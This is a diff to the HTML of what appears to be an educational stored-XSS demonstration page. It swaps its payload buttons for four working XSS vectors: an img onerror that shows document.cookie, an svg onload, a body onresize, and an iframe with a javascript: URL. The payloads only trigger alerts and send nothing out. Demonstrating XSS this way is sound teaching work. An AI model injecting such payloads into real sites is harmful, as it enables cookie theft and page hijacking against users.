@@ -195,14 +195,17 @@
     <div class="attack-box">
         <h3>🔴 STORED XSS — CLICK A PAYLOAD TO INJECT IT</h3>
         <div class="attack-payloads">
-            <button class="payload-btn" onclick="injectPayload(this.textContent)">
-                &lt;script&gt;alert('XSS Attack! Stored in localStorage')&lt;/script&gt;
+            <button class="payload-btn" onclick="injectPayload(`<img src=x onerror=alert('HACKED! Cookie: '+document.cookie)>`)">
+                &lt;img src=x onerror=alert('HACKED! Cookie: '+document.cookie)&gt;
             </button>
-            <button class="payload-btn" onclick="injectPayload(this.textContent)">
-                &lt;img src=x onerror="alert('Image tag XSS!')"&gt;
+            <button class="payload-btn" onclick="injectPayload(`<svg onload=alert('SVG Attack! Page: '+document.URL)>`)">
+                &lt;svg onload=alert('SVG Attack! Page: '+document.URL)&gt;
             </button>
-            <button class="payload-btn" onclick="injectPayload(this.textContent)">
-                &lt;svg onload="alert('SVG XSS — no script tag needed!')"&gt;
+            <button class="payload-btn" onclick="injectPayload(`<body onresize=alert('Body event XSS!')>`)">
+                &lt;body onresize=alert('Body event XSS!')&gt;
+            </button>
+            <button class="payload-btn" onclick="injectPayload(`<iframe src=javascript:alert('iFrame XSS!')>`)">
+                &lt;iframe src=javascript:alert('iFrame XSS!')&gt;
             </button>
         </div>
     </div>
